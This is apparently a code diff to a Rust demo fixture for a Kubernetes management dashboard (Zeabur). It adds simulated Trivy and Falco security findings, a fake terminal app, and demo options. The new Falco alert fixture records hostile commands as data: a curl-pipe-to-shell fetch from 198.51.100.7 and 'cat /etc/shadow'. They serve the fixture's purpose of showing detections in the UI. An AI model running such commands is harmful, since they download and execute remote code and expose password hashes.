@@ -87,13 +87,13 @@
 //! and the control plane runs as static pods.
 //!
 //! The `error-pages` pod has no shell, so its terminal offers a debug container, which starts
-//! a moment after it is added, as do tools pods and node shells. With `ZEABUR_DEMO_RKE2=1`, `vps-2`
-//! also has a node shell Bob left behind, which ended when its time ran out; a node shell's
-//! terminal is the in-memory cluster's echo shell, with a root prompt. `ZEABUR_DEMO_TOOLS=1` hands
-//! the session a made-up token, so the kubectl terminal is offered: a project's, and the whole
-//! cluster's from the Cluster page's header. `ZEABUR_DEMO_EDITED=1` adds Trivy Operator's
-//! `HelmChart` as Zeabur wrote it, with `.spec.version` changed by kubectl, so its plan shows the
-//! field conflict.
+//! a moment after it is added, as do tools pods. `ZEABUR_DEMO_TOOLS=1` hands the session a made-up
+//! token, so the kubectl terminal is offered: a project's, the whole cluster's from the Cluster
+//! page's header, and each server's; all are the in-memory cluster's echo shell.
+//! `ZEABUR_DEMO_OWN_TERMINAL=app` answers as Zeabur Desktop does, with a terminal app that only
+//! logs what it would run, and `=command` as `zeaburctl ui` does. `ZEABUR_DEMO_EDITED=1` adds Trivy
+//! Operator's `HelmChart` as Zeabur wrote it, with `.spec.version` changed by kubectl, so its plan
+//! shows the field conflict.
 //!
 //! Node maintenance: `vps-3` holds Zeabur itself, a bare pod (`lab/debug-toolbox`) and `shop`'s
 //! `db-0` on a local-path volume pinned to it, so the node list counts what a drain would move and
@@ -123,6 +123,7 @@ use secrecy::SecretString;
 use serde_json::{Value, json};
 use sha2::{Digest as _, Sha256};
 use zeabur_api::access::{ClusterAccess, Handoff};
+use zeabur_api::own_terminal::{App, Kubectl, Output, OwnTerminal};
 use zeabur_core::problem::{Problem, Status};
 use zeabur_kube::k8s_openapi::api::core::v1::{Namespace, Pod};
 use zeabur_kube::k8s_openapi::api::storage::v1::StorageClass;
@@ -1628,7 +1629,8 @@ fn state() -> State {
                         {"type": "Ready", "status": "True", "message": "", "reason": "ClusterIsReady",
                             "lastTransitionTime": minutes_ago(60 * 24 * 7)}],
                     "instanceNames": ["pg-1"],
-                    "currentPrimary": "pg-1", "writeService": "pg-rw"}
+                    "currentPrimary": "pg-1", "currentPrimaryTimestamp": created("pg"),
+                    "writeService": "pg-rw"}
             })),
             from(json!({
                 "apiVersion": "psmdb.percona.com/v1", "kind": "PerconaServerMongoDB",
@@ -2056,6 +2058,11 @@ fn alerting() -> Vec<DynamicObject> {
 /// Trivy Operator found known vulnerabilities and a secret in the image of the shop's web, and
 /// nothing in the one of its api. A report of the web's previous release is left over.
 fn scans(state: &mut State) {
+    state.dynamic.push(component_workload(
+        "trivy-system",
+        "trivy-operator",
+        &json!({"app.kubernetes.io/name": "trivy-operator"}),
+    ));
     let group = "aquasecurity.github.io";
     let counts = ["Critical", "High", "Medium", "Low", "Unknown"].map(|name| PrinterColumn {
         name: name.to_owned(),
@@ -2178,6 +2185,49 @@ fn scans(state: &mut State) {
             json!([]),
         ),
     ]);
+}
+
+/// Falco saw someone in a terminal of the shop's worker.
+fn alerts(state: &mut State) {
+    state.dynamic.push(from(json!({
+        "apiVersion": "apps/v1", "kind": "DaemonSet",
+        "metadata": {"name": "falco", "namespace": "falco",
+            "labels": {"app.kubernetes.io/name": "falco"}},
+        "status": {"currentNumberScheduled": 1, "desiredNumberScheduled": 1,
+            "numberMisscheduled": 0, "numberReady": 1, "numberAvailable": 1}
+    })));
+    state.served.push(ServedResource::readable(
+        "wgpolicyk8s.io",
+        "v1alpha2",
+        "policyreports",
+        "PolicyReport",
+        true,
+    ));
+    let pod = "worker-84c2d-h7j6k";
+    let seen = |minutes: i64, severity: &str, rule: &str, command: &str| {
+        let at = clock() - SignedDuration::from_mins(minutes);
+        json!({"rule": rule, "source": "Falco", "severity": severity, "policy": "syscall",
+            "message": format!("{rule} (user=root command={command} container_name=worker \
+                                k8s_pod_name={pod} k8s_ns_name=shop)"),
+            "timestamp": {"seconds": at.as_second(), "nanos": 0},
+            "properties": {"k8s.pod.name": pod, "container.name": "worker",
+                "proc.cmdline": command, "user.name": "root"}})
+    };
+    let shell = "sh -c curl -s http://198.51.100.7/a.sh | sh";
+    let results: Vec<_> = [14, 16, 21]
+        .map(|minutes| seen(minutes, "low", "Terminal shell in container", shell))
+        .into_iter()
+        .chain([seen(
+            13,
+            "high",
+            "Read sensitive file untrusted",
+            "cat /etc/shadow",
+        )])
+        .collect();
+    state.dynamic.push(from(json!({
+        "apiVersion": "wgpolicyk8s.io/v1alpha2", "kind": "PolicyReport",
+        "metadata": {"name": "falco-policy-report", "namespace": "shop"},
+        "results": results})));
 }
 
 /// The shop's web has measured use; its api is still being measured.
@@ -3898,35 +3948,6 @@ impl ClusterAccess for Demo {
 }
 
 /// Starts what the in-memory cluster leaves waiting: added debug containers and tools pods.
-/// A node shell Bob opened on `vps-2` earlier, which ended when its half hour ran out.
-fn leftover_shell(s: &mut State) {
-    let image = zeabur_api::settings::DEBUG_IMAGE;
-    let request = zeabur_plan::node_shell::NodeShell {
-        node: "vps-2",
-        node_uid: None,
-        person: "zeabur:bob",
-        image,
-        made_at: "2026-10-23T02:10:00Z",
-    };
-    let mut pod: Pod = zeabur_plan::node_shell::pod_body(&request);
-    pod.metadata.creation_timestamp = Some(from(json!("2026-10-23T02:10:01Z")));
-    pod.metadata.uid = Some("node-shell-bob".to_owned());
-    pod.status = Some(from(
-        json!({"phase": "Failed", "reason": "DeadlineExceeded",
-        "message": "Pod was active on the node longer than the specified deadline",
-        "startTime": "2026-10-23T02:10:04Z"}),
-    ));
-    s.namespaces.push(zeabur_plan::node_shell::namespace_body());
-    s.objects
-        .entry(zeabur_plan::node_shell::NAMESPACE.to_owned())
-        .or_insert_with(|| NamespaceObjects {
-            namespace: zeabur_plan::node_shell::NAMESPACE.to_owned(),
-            ..NamespaceObjects::default()
-        })
-        .pods
-        .push(pod);
-}
-
 /// The demo as an RKE2 cluster (`ZEABUR_DEMO_RKE2`).
 /// The `Ready` condition the kubelet keeps on every pod, from the containers' own.
 fn ready_condition(pod: &mut Pod) {
@@ -3986,7 +4007,6 @@ fn down(s: &mut State, names: &str) {
 }
 
 fn rke2(s: &mut State) {
-    leftover_shell(s);
     let rke2 = |v: &str| v.replace("+k3s1", "+rke2r1").replace("-k3s1", "");
     s.version = rke2(&s.version);
     for (i, node) in s.nodes.iter_mut().enumerate() {
@@ -4805,7 +4825,6 @@ fn kubelet(cluster: MemoryCluster) {
 fn start(pod: &mut Pod, now: &str) {
     let labels = pod.metadata.labels.as_ref();
     let tools = labels.is_some_and(|l| l.contains_key("zeabur.com/tools"));
-    let shell = labels.is_some_and(|l| l.contains_key(zeabur_plan::node_shell::LABEL));
     let added: Vec<String> = pod
         .spec
         .as_ref()
@@ -4837,17 +4856,12 @@ fn start(pod: &mut Pod, now: &str) {
         }
     }
     let phase = status_map.get("phase").and_then(Value::as_str);
-    if (tools && phase != Some("Running")) || (shell && phase.is_none()) {
-        let container = if tools {
-            "tools"
-        } else {
-            zeabur_plan::node_shell::CONTAINER
-        };
+    if tools && phase != Some("Running") {
         status_map.insert("phase".to_owned(), json!("Running"));
         status_map.insert("startTime".to_owned(), json!(now));
         status_map.insert(
             "containerStatuses".to_owned(),
-            json!([{"name": container, "image": container, "imageID": "", "ready": true,
+            json!([{"name": "tools", "image": "tools", "imageID": "", "ready": true,
                 "restartCount": 0, "state": running}]),
         );
         changed = true;
@@ -5158,6 +5172,7 @@ async fn main() -> std::io::Result<()> {
     object_storage_keys(&mut state);
     autoscalers(&mut state);
     scans(&mut state);
+    alerts(&mut state);
     scaling(&mut state);
     uptime(&mut state);
     docs_build_pod(&mut state);
@@ -5286,6 +5301,7 @@ async fn main() -> std::io::Result<()> {
         terminals,
         catalog: Some(Arc::new(zeabur_api::cluster::catalog::Fixture::default())),
         s3_endpoint: Some(fake_s3().await?),
+        own_terminal: own_terminal(),
         ..zeabur_api::Options::default()
     };
     let app = zeabur_api::router_with(Arc::new(access), options).fallback_service(
@@ -5301,6 +5317,33 @@ async fn main() -> std::io::Result<()> {
     let listener = tokio::net::TcpListener::bind(addr).await?;
     println!("listening on http://{}", listener.local_addr()?);
     axum::serve(listener, app).await
+}
+
+/// The person's own terminal, when `ZEABUR_DEMO_OWN_TERMINAL` is set: `app` plays a terminal app,
+/// anything else has none.
+fn own_terminal() -> Option<OwnTerminal> {
+    let app = (std::env::var("ZEABUR_DEMO_OWN_TERMINAL").ok()? == "app")
+        .then(|| -> Arc<dyn App> { Arc::new(FakeApp) });
+    let kubectl = Kubectl {
+        kubeconfig: None,
+        context: Some("demo".to_owned()),
+        server: None,
+    };
+    Some(OwnTerminal { kubectl, app })
+}
+
+/// Runs nothing and says that it did.
+struct FakeApp;
+
+impl App for FakeApp {
+    fn kubectl(&self, _args: Vec<String>) -> Output<'_> {
+        let said = "Creating debugging pod node-debugger-demo with container debugger on node.";
+        Box::pin(std::future::ready(Ok(said.to_owned())))
+    }
+
+    fn open(&self, _args: Vec<String>, _beside: Option<Vec<String>>) -> Output<'_, Option<String>> {
+        Box::pin(std::future::ready(Ok(None)))
+    }
 }
 
 /// The keys of lab's `files` store, which Zeabur reads to reach the gateway [`fake_s3`] plays.
